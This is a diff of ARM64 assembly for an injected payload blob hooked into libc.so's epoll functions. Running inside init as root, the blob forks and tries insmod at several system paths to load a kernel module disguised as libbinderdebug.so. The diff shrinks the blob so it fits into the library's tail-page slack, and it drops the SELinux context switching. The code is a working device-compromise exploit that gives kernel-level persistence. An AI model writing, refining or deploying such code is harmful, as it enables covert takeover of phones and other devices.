@@ -8,6 +8,15 @@
     .global libcxx_first_inst_copy
     .data
 
+// dby2.3 slim blob: <592B so the libc.so epoll-family trigger can LAND
+// (run 3: 896B blob > 592B tail-page slack = every libc.so candidate
+// rejected). Changes vs dby2.2:
+//   - SELinux /proc/self/attr/exec writes dropped (init keeps
+//     cap_sys_module; each failed execve simply falls to the next path)
+//   - three static insmod paths: /vendor/bin, /system/bin, /system/xbin
+//   - single fork (parent returns to init immediately; child execs)
+//   - only x0-x9 saved (the blob never touches x19-x30; return path and
+//     the displaced-instruction slot stay bit-compatible with dby2.2)
 
 libcxx_data:
 
@@ -15,23 +24,15 @@ mutex_file:
     .asciz "/dev/df"
 exec_fail_file:
     .asciz "/dev/dfie0"
-attr_exec:
-    .asciz "/proc/self/attr/exec"
-ctx_vm:
-    .asciz "u:r:vendor_modprobe:s0"
-ctx_vm_end:
-ctx_init:
-    .asciz "u:r:init:s0"
-ctx_init_end:
 insmod_v:
     .asciz "/vendor/bin/insmod"
-insmod_v_end:
 insmod_s:
     .asciz "/system/bin/insmod"
-insmod_s_end:
+insmod_x:
+    .asciz "/system/xbin/insmod"
 ko_target:
     .ascii "/vendor/lib64/libbinderdebug.so\0"
-    .skip 32, 0                             /* pad to 64 bytes — longest candidate path */
+    .skip 32, 0                             /* pad to 64 bytes - longest candidate path */
     .balign 4
     .global libcxx_ko_target_off
 libcxx_ko_target_off:
@@ -39,32 +40,39 @@ libcxx_ko_target_off:
 
     .align 4
 
+// argv = {path, ko_target, NULL} on a scratch frame, execve, fall through
+// when it fails.
+.macro exec_try exelbl
+    sub     sp, sp, 32
+    adr     x0, \exelbl
+    adr     x1, ko_target
+    stp     x0, x1, [sp]
+    str     xzr, [sp, #16]
+    mov     x1, sp
+    mov     x8, #SYS_execve
+    svc     0
+    add     sp, sp, 32
+.endm
+
 libcxx_start:
     stp x0, x1, [sp, #-16]!
     stp x2, x3, [sp, #-16]!
     stp x4, x5, [sp, #-16]!
     stp x6, x7, [sp, #-16]!
     stp x8, x9, [sp, #-16]!
-    stp x26, x27, [sp, #-16]!
-    stp x28, x29, [sp, #-16]!
-    str x30, [sp, #-16]!
 
     // Detect root uid = 0
     mov     x8, SYS_getuid
     svc     0
     cbnz    w0, return
 
-    // Detect init tid = 1
-    // We need thread 1 to use the default namespace. On HOS init never logs
-    // through iostream, which is why the trigger hook lives on the epoll
-    // family in libc.so - but the payload still belongs to init's main
-    // thread only, whoever summoned it.
+    // Detect init tid = 1 (payload belongs to init's main thread only,
+    // whoever summoned it)
     mov     x8, SYS_gettid
     svc     0
     cmp     w0, 1
     bne     return
 
-    // To avoid later call of hook to execute payload, create file as mutex.
     // Mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0)
     mov     x0, -100
     adr     x1, mutex_file
@@ -72,36 +80,10 @@ libcxx_start:
     mov     x3, xzr
     mov     x8, #SYS_openat
     svc     0
-
-    // return if fail to open (file exist)
     tbnz    w0, #31, return
 
-    sub     sp, sp, 16
-
-    // syscall(SYS_gettid);
-    mov     x8, SYS_gettid
-    svc     0
-    str     w0, [sp, 8]
-
-    // clone(CLONE_CHILD_SETTID   |
-    //       CLONE_CHILD_CLEARTID |
-    //       SIGCHLD, 0, NULL, NULL, &ctid)
-    mov     x8, SYS_clone
-    add     x4, sp, 8           // ctid
-    mov     x3, xzr              // newtls
-    mov     x2, xzr              // ptid
-    mov     x1, xzr              // stack
-    movl    x0, (CLONE_CHILD_SETTID | CLONE_CHILD_CLEARTID | SIGCHLD)
-    svc     0
-    str     w0, [sp, 8]         // save id
-    add     sp, sp, 16
-
-    cbnz    w0, return          // parent returns to init
-
-    // ── worker child ──────────────────────────────────────────────────────
-    sub     sp, sp, 32
-
-    // Fork grandchild: set SELinux exec context → execve insmod
+    // One fork: the parent returns to init at once (no watchdog stall),
+    // the child runs the insmod attempts.
     mov     x0, #SIGCHLD
     mov     x1, xzr
     mov     x2, xzr
@@ -109,20 +91,15 @@ libcxx_start:
     mov     x4, xzr
     mov     x8, #SYS_clone
     svc     0
-    cbnz    w0, myexit
+    cbnz    w0, return
 
-    // ── grandchild: insmod the KO ─────────────────────────────────────────
-    // Upstream assumed /vendor/bin/insmod under u:r:vendor_modprobe:s0. HOS
-    // may ship the toybox insmod applet at /system/bin/insmod instead, or
-    // allow module loading from init itself, so every (context, path) combo
-    // is tried in turn; each execve returning means that combo failed.
-    try_exec ctx_vm, ctx_vm_end, insmod_v
-    try_exec ctx_init, ctx_init_end, insmod_v
-    try_exec ctx_init, ctx_init_end, insmod_s
-    try_exec ctx_vm, ctx_vm_end, insmod_s
+    // child: try insmod paths in turn
+    exec_try insmod_v
+    exec_try insmod_s
+    exec_try insmod_x
 
-    // Every execve failed. Leave a marker so the run log can tell "no insmod
-    // binary / no transition allowed" apart from "kernel rejected the module".
+    // Every execve failed. Leave a marker so the run log can tell
+    // "no insmod binary / no exec allowed" apart from a kernel rejection.
     mov     x0, -100
     adr     x1, exec_fail_file
     movl    x2, (O_CREAT|O_EXCL|O_CLOEXEC)
@@ -130,15 +107,11 @@ libcxx_start:
     mov     x8, #SYS_openat
     svc     0
 
-myexit:
     mov     x0, #1
     mov     x8, #SYS_exit
     svc     0
 
 return:
-    ldr x30, [sp], #16
-    ldp x28, x29, [sp], #16
-    ldp x26, x27, [sp], #16
     ldp x8, x9, [sp], #16
     ldp x6, x7, [sp], #16
     ldp x4, x5, [sp], #16
